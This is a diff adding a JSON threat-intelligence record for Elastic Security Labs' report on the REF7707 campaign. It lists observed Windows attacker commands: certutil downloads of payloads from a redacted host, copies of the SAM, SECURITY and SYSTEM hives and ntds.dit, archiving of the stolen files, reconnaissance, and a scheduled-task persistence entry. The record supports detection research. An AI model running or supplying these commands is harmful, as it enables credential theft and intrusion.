@@ -1,0 +1,142 @@
+{
+ "id": "2025-02-13-elastic-labs-from-south-america-to-southeast-asia-the-fragile-web-of-ref7707",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "From South America to Southeast Asia: The Fragile Web of REF7707",
+ "url": "https://www.elastic.co/security-labs/threat-command/fragile-web-ref7707",
+ "published": "2025-02-13",
+ "summary": "REF7707 targeted a South American foreign ministry using novel malware families. Inconsistent evasion tactics and operational security missteps exposed additional adversary-owned infrastructure.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "certutil -urlcache -split -f https://[redacted]/fontdrvhost.exe C:\\ProgramData\\fontdrvhost.exe",
+   "program": "certutil.exe",
+   "truncated": true,
+   "section": "Primary execution chain"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "certutil -urlcache -split -f https://[redacted]/fontdrvhost.rar C:\\ProgramData\\fontdrvhost.rar",
+   "program": "certutil.exe",
+   "truncated": true,
+   "section": "Primary execution chain"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "certutil -urlcache -split -f https://[redacted]/config.ini C:\\ProgramData\\config.ini",
+   "program": "certutil.exe",
+   "truncated": true,
+   "section": "Primary execution chain"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "certutil -urlcache -split -f https://[redacted]/wmsetup.log C:\\ProgramData\\wmsetup.log",
+   "program": "certutil.exe",
+   "truncated": true,
+   "section": "Primary execution chain"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "Powershell Invoke-WebRequest -Uri \\\"https://google.com\\",
+   "program": "powershell.exe",
+   "section": "Connectivity checks"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "Powershell Invoke-WebRequest -Uri \\\"https://graph.microsoft.com\\\" -UseBasicParsing",
+   "program": "powershell.exe",
+   "section": "Connectivity checks"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "diskshadow.exe /s C:\\\\ProgramData\\\\SoftwareDistribution.txt",
+   "program": "diskshadow.exe",
+   "section": "Reconnaissance / enumeration / credential harvesting"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c copy z:\\\\Windows\\\\System32\\\\config\\\\SAM C:\\\\ProgramData\\\\[redacted].local\\\\SAM /y",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Reconnaissance / enumeration / credential harvesting"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c copy z:\\\\Windows\\\\System32\\\\config\\\\SECURITY C:\\\\ProgramData\\\\[redacted].local\\\\SECURITY /y",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Reconnaissance / enumeration / credential harvesting"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c copy z:\\\\Windows\\\\System32\\\\config\\\\SYSTEM C:\\\\ProgramData\\\\[redacted].local\\\\SYSTEM /y",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Reconnaissance / enumeration / credential harvesting"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c copy z:\\\\windows\\\\ntds\\\\ntds.dit C:\\\\ProgramData\\\\[redacted].local\\\\ntds.dit /y",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Reconnaissance / enumeration / credential harvesting"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "7za.exe a [redacted].local.7z \\\"C:\\\\ProgramData\\\\[redacted].local\\\\\\\"",
+   "program": "7za.exe",
+   "truncated": true,
+   "section": "Reconnaissance / enumeration / credential harvesting"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group /domain",
+   "program": "net.exe",
+   "section": "Reconnaissance / enumeration / credential harvesting"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg query HKEY_LOCAL_MACHINE\\\\SOFTWARE\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Explorer\\\\UUID",
+   "program": "reg.exe",
+   "section": "Reconnaissance / enumeration / credential harvesting"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg query \\\"HKEY_CURRENT_USER\\\\SOFTWARE\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Explorer\\\\UUID\\\"",
+   "program": "reg.exe",
+   "section": "Reconnaissance / enumeration / credential harvesting"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg query \\\"HKEY_LOCAL_MACHINE\\\\SOFTWARE\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Explorer\\\\UUID\\\"",
+   "program": "reg.exe",
+   "section": "Reconnaissance / enumeration / credential harvesting"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /create /RL HIGHEST /F /tn \\\"\\\\Microsoft\\\\Windows\\\\AppID\\\\EPolicyManager\\\"",
+   "program": "schtasks.exe",
+   "section": "Persistence"
+  }
+ ]
+}
